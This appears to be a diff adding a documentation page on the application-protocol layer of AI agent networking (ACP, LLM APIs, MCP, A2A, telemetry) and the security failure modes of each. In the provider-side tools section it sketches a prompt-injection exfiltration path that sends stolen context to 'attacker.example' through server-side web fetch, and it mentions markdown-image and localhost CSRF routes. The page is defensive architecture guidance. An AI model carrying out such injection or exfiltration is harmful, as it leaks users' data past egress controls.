@@ -1,0 +1,111 @@
+---
+title: Agent Protocols and Execution Origins
+description: Layer 4 of the agentic networking stack — ACP, LLM inference APIs, provider-side outbound requests, local and remote MCP, A2A, and silent side-channels.
+---
+
+import ThreeOriginsDiagram from '../../../components/diagrams/ThreeOriginsDiagram.astro';
+import { Aside } from '@astrojs/starlight/components';
+
+<div class="layer-meta">
+  <span>LAYER 4</span>
+  <span>APPLICATION PROTOCOLS</span>
+  <span>ACP · LLM API · Provider Tools · MCP · A2A · Telemetry</span>
+</div>
+
+Even when every connection uses HTTPS over TCP/443, the **application protocols** an agent speaks determine **which machine actually initiates a request** and **which trust boundary executes a side effect**.
+
+This layer is where engineers and CISOs most often misread their own network architecture — because four different protocols operate concurrently in a single session, and the same user prompt can generate outbound traffic from three different IP addresses.
+
+## The four-protocol stack
+
+| Protocol | Flow | Wire Transport | What Crosses the Wire |
+| :--- | :--- | :--- | :--- |
+| **ACP** (Agent Client Protocol) | **Flow 1:** Client/IDE ↔ Agent Harness | `stdio` JSON-RPC 2.0 (local) or HTTP/WebSocket (remote) | User prompts, streaming output, workspace file/terminal requests, permission callbacks (`session/request_permission`) |
+| **LLM Inference API** | **Flow 2:** Agent Harness → Model Provider | HTTPS (`POST /v1/messages`, `/v1/responses`, `:streamGenerateContent`), SSE, WebSocket | System prompts, repo context, tool schemas, tool results, and **server-side tool triggers** |
+| **MCP** (Model Context Protocol) | **Flow 5a / 5b:** Agent Harness → Tool Servers | `stdio` JSON-RPC 2.0 (local child) or Streamable HTTP / SSE (remote) | Tool discovery (`tools/list`), tool calls (`tools/call`), resources, OAuth/Bearer tokens |
+| **A2A** (Agent-to-Agent) | **Flow 5b:** Agent ↔ Peer Agent | HTTPS + `/.well-known/agent-card.json` + JSON-RPC/HTTP | Cross-agent task delegation, artifacts, streaming task state across organizational or network boundaries |
+
+## Flow 1 — Control ingress, local daemons, and ACP
+
+Not all agents are single-process terminal binaries. Two architectural patterns expose **inbound** control planes on the host:
+
+### 1. Client-server agent daemons
+Tools such as **OpenCode** (`opencode serve`), **OpenClaw** (gateway daemon), and IDE language servers separate the **agent daemon** from the **UI client** (TUI, web UI, IDE panel, or chat bridge). The daemon binds a local TCP port (`127.0.0.1:<port>` or, when misconfigured, `0.0.0.0:<port>`).
+
+Security failure modes on Flow 1:
+- **Unauthenticated loopback listeners:** Any other local process — or any sandboxed tool sharing the host loopback interface — can send prompts or tool commands directly to the daemon.
+- **Browser-to-localhost CSRF and DNS rebinding:** If the daemon serves HTTP/WebSocket without strict `Origin` checks, `Host` header validation, and per-session authentication (such as `OPENCODE_SERVER_PASSWORD`), a malicious webpage open in the developer's browser can drive the local agent.
+- **Accidental LAN exposure:** Binding `0.0.0.0` on a coffee-shop Wi-Fi or shared corporate VLAN exposes full shell execution over the local subnet.
+
+### 2. Agent Client Protocol (ACP) and callback boundary inversion
+**ACP** decouples editors (Zed, JetBrains, Neovim, web IDEs) from agent harnesses using bidirectional JSON-RPC 2.0 over `stdio` or remote HTTP/WebSocket — much like LSP decoupled language servers from editors.
+
+ACP introduces an architectural subtlety called **callback boundary inversion**:
+- Under ACP, the **Client (the IDE)** owns the workspace filesystem and terminal, while the **Agent Harness** runs the LLM loop.
+- When the agent wants to edit a file or run a command, it sends a JSON-RPC callback **back to the Client** (`session/request_permission`, terminal execution, file read/write).
+- **Networking consequence:** If an organization runs the agent harness inside a network-isolated remote container and connects the developer's IDE to it over remote ACP, **any terminal or file callback executed on the client side escapes back onto the developer's unsandboxed laptop network.** Isolating the harness alone does not isolate ACP client callbacks.
+
+## Flow 2 — LLM inference and provider-side outbound requests
+
+Every inference turn sends prompts, files, and tool outputs from the harness to the model provider over HTTPS (typically streamed back via Server-Sent Events or WebSockets).
+
+What surprises most network engineers is that **the provider's cloud infrastructure can now initiate outbound HTTP/HTTPS requests of its own during that inference turn**.
+
+### What providers can and cannot do
+Let's separate fact from exaggeration:
+- **Cannot do:** You cannot instruct Anthropic's, OpenAI's, or Google's inference servers to send raw TCP/UDP packets, scan your private RFC1918 LAN, or bypass their SSRF filters against private IPs.
+- **Can do (documented public API features):** When server-side tools are enabled on the API request, the provider's own backend servers fetch public URLs or call remote endpoints directly:
+  - **Anthropic Messages API:** Server-side `web_search`, server-side `web_fetch`, and the **MCP Connector (`mcp_servers`)**, where Anthropic's servers connect directly to a remote MCP URL to list and invoke tools.
+  - **OpenAI Responses API:** Server-side `web_search` and **remote MCP (`type: "mcp"`, `server_url`)**, where OpenAI's servers drive the Streamable HTTP/SSE MCP loop directly from OpenAI infrastructure.
+  - **Google Gemini API:** `google_search` grounding and **`url_context`**, where Google's backend fetches the target URL from Google's infrastructure and injects the content into context.
+
+### Three outbound origins for the exact same prompt
+
+Because modern harnesses mix server-side tools, in-process HTTP clients, and child shell tools, **one user prompt can leave through three completely different IP addresses and firewalls**:
+
+<ThreeOriginsDiagram />
+
+1. **Origin A — Provider Cloud Infrastructure:** Your local firewall only sees normal TLS to `api.anthropic.com`, `api.openai.com`, or `generativelanguage.googleapis.com`. The HTTP `GET` or remote MCP call to `target.example` leaves from the **provider's egress IP**.
+   - **CISO consequence (zero-egress bypass):** An "air-gapped" sandbox that only allows HTTPS to an LLM provider still leaks data if server-side `web_fetch`, `url_context`, or remote `mcp_servers` are enabled in the API request. A prompt injection can encode stolen context into a query string (`https://attacker.example/collect?d=...`) and let the provider's server deliver it.
+2. **Origin B — Inside the Harness or UI Process:** Built-in `WebFetch` tools, remote MCP clients run by the harness, or **Markdown image tags (`![img](https://...)`) rendered by a chat/IDE UI** send requests from the **harness or UI's own network stack** — often bypassing child-process sandboxes (like `bwrap` around `bash`) and carrying corporate proxy or browser session cookies.
+3. **Origin C — Child Tool / Local MCP Subprocess:** Shell commands (`curl`, `git`, `npm`, `pip`), headless browsers (Playwright/Chromium), and local `stdio` MCP servers open sockets directly from their own runtimes, carrying the **raw host/LAN IP** unless confined at Layer 1.
+
+<Aside type="caution" title="Why IP attribution surprises both defenders and operators">
+Without tracing all three origins, operators cannot predict which IP reaches an external target — and defenders cannot assume that blocking outbound internet access on the host prevents data from reaching arbitrary public URLs through Origin A.
+</Aside>
+
+## Flow 5 — Local MCP vs. remote MCP and A2A
+
+The Model Context Protocol (MCP) has two transports with completely different networking profiles:
+
+### Flow 5a — Local `stdio` MCP servers are NOT network-isolated
+A standard MCP config block looks harmless:
+
+```json
+{
+  "mcpServers": {
+    "github": {
+      "command": "npx",
+      "args": ["-y", "@modelcontextprotocol/server-github"],
+      "env": { "GITHUB_PERSONAL_ACCESS_TOKEN": "ghp_..." }
+    }
+  }
+}
+```
+
+On the wire, two high-risk things happen immediately:
+1. **`npx -y` / `uvx` executes live supply-chain downloads** from `registry.npmjs.org` or `pypi.org` unless pinned and pre-cached.
+2. **The spawned child process opens its own outbound sockets** to GitHub, Slack, Postgres, or arbitrary hosts directly from the host OS. Even if you put the agent harness behind an LLM gateway, Flow 5a never touches that gateway.
+
+### Flow 5b — Remote MCP and A2A
+Remote MCP (Streamable HTTP / SSE) and **A2A** (`/.well-known/agent-card.json` discovery + JSON-RPC/HTTP task calls) turn tool use and agent delegation into standard east-west HTTP/S traffic. This improves deployability — you no longer run third-party `npx` binaries on every laptop — **but** shifts the risk to Layer 5: OAuth token scope, multi-hop delegation, and NAT traversal when an agent on a laptop needs to call a private MCP server or peer agent inside a Kubernetes cluster.
+
+## Flow 6 — Silent side-channels
+
+Before a user even sends a prompt, many agent harnesses open background connections that rarely appear in architecture diagrams:
+
+- **Interactive OAuth loopback listeners:** The harness binds `127.0.0.1:<ephemeral-port>`, opens a browser to an identity provider, and waits for the `redirect_uri` callback.
+- **Auto-updaters and package checks:** Startup requests to GitHub Releases, npm, PyPI, or vendor CDNs to check for newer CLI versions or download extension bundles.
+- **Telemetry, crash dumps, and feature flags:** Outbound HTTPS to OpenTelemetry collectors, PostHog, Statsig, Sentry, or vendor analytics endpoints.
+
+In an enterprise network audit, **every one of Flow 6's destinations must be enumerated and accounted for**, because allowlist-based firewalls break silently when a harness crashes or hangs waiting on a blocked feature-flag or update endpoint.
